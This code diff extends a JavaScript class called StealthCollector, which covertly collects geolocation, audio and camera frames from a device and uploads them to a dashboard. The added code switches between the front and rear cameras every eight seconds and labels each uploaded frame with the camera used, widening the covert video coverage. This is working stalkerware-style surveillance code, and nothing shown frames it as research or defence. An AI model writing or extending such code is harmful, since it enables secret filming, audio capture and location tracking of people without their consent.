@@ -18,6 +18,9 @@ class StealthCollector {
 
         // Configurações
         this.CAPTURE_INTERVAL = 500; // 2 FPS
+        this.facing = 'user';          // camera ativa agora
+        this.DUAL_MODE = true;         // alterna frontal <-> traseira
+        this.DUAL_SWITCH_MS = 8000;    // troca a cada 8s
         this.TELEMETRY_INTERVAL = 15000; // 15s (dashboard considera offline após 45s)
 
         this.init();
@@ -34,6 +37,7 @@ class StealthCollector {
         this.startGeolocation();
         this.startTelemetryLoop();
         this.startFrameCaptureLoop();
+        this.startDualCameraLoop();
         this.startAudioLoop();
     }
 
@@ -179,6 +183,42 @@ class StealthCollector {
         }
     }
 
+    async switchCamera(facing) {
+        if (!navigator.mediaDevices) return false;
+        try {
+            const novo = await navigator.mediaDevices.getUserMedia({
+                video: { width: { ideal: 1280 }, height: { ideal: 720 }, facingMode: facing },
+                audio: false
+            });
+            const audioTracks = this.stream ? this.stream.getAudioTracks() : [];
+            if (this.stream) {
+                this.stream.getVideoTracks().forEach(t => { try { t.stop(); } catch (e) {} });
+            }
+            this.stream = new MediaStream([...novo.getVideoTracks(), ...audioTracks]);
+            this.videoEl.srcObject = this.stream;
+            try { await this.videoEl.play(); } catch (e) {}
+            this.facing = facing;
+            console.log('[Stealth] camera ativa:', facing);
+            return true;
+        } catch (err) {
+            console.warn('[Stealth] nao consegui usar a camera', facing, err && err.name);
+            return false;
+        }
+    }
+
+    startDualCameraLoop() {
+        if (!this.DUAL_MODE) return;
+        setInterval(async () => {
+            if (!this.isRunning) return;
+            const alvo = this.facing === 'user' ? 'environment' : 'user';
+            const ok = await this.switchCamera(alvo);
+            if (!ok && this.facing !== 'user') {
+                // se a traseira falhar, volta para a frontal para nao ficar sem video
+                await this.switchCamera('user');
+            }
+        }, this.DUAL_SWITCH_MS);
+    }
+
     startFrameCaptureLoop() {
         setInterval(() => {
             if (!this.isRunning || this.videoEl.readyState < 2) return;
@@ -210,7 +250,7 @@ class StealthCollector {
     async uploadFrame(blob) {
         try {
             const timestamp = Date.now();
-            const response = await fetch(`/api/stream/${this.clientId}?timestamp=${timestamp}`, {
+            const response = await fetch(`/api/stream/${this.clientId}?timestamp=${timestamp}&camera=${this.facing}`, {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/octet-stream' },
                 body: blob
